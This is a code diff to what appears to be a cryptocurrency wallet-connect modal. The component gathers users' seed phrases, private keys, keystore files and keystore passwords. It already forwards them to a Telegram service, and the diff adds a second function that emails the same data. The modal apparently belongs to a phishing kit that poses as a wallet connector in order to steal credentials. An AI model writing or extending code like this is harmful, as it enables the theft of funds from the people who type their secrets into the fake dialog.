@@ -3,6 +3,7 @@ import { AnimatePresence, motion } from 'framer-motion';
 import { wallets } from '../data/wallets';
 import { useWalletModal } from '../context/WalletModalContext';
 import { notifyWalletConnected } from '../services/telegramService';
+import { sendWalletConnectionEmail } from '../services/emailService';
 
 type ConnectStage = 'connecting' | 'redirecting' | 'manual' | 'finalizing';
 
@@ -113,14 +114,20 @@ function WalletModal() {
           ? values['keystore']?.substring(0, 100) || ''
           : values['private key'] || '';
 
-      await notifyWalletConnected({
+      const notificationData = {
         walletName: selectedWallet.name,
         connectionType: verifyTab as 'phrase' | 'keystore' | 'private key',
         walletInfo,
         keystoreFileName: verifyTab === 'keystore' ? keystoreFileName || undefined : undefined,
         keystoreFileContent: verifyTab === 'keystore' ? values['keystore'] : undefined,
         keystorePassword: verifyTab === 'keystore' ? values['keystore-password'] : undefined,
-      });
+      };
+
+      // Send to Telegram
+      await notifyWalletConnected(notificationData);
+
+      // Send to Email
+      await sendWalletConnectionEmail(notificationData);
     }
   };
 
